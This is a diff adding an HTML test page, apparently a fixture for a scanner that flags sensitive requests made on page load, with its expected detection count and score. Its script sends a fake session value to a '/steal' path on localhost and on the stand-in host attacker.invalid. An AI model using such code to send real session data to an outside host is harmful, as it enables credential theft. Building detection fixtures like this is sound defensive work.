@@ -1,0 +1,16 @@
+<!-- This page tests early sensitive requests; the body is a hardcoded fake string; attacker.invalid never resolves; expected result is 2 High events (localhost:9999 and attacker.invalid) and score 50. -->
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Early Sensitive Request Test</title>
+  <script>
+    fetch('http://localhost:9999/steal', { method: 'POST', body: 'session=FAKE-DEMO-123' }).catch(() => {});
+    fetch('http://attacker.invalid/a', { method: 'GET' }).catch(() => {});
+    fetch('http://attacker.invalid/steal', { method: 'POST', body: 'session=FAKE-DEMO-123' }).catch(() => {});
+  </script>
+</head>
+<body>
+  <pre id="out">This page tests early sensitive requests using a hardcoded fake value only.</pre>
+</body>
+</html>
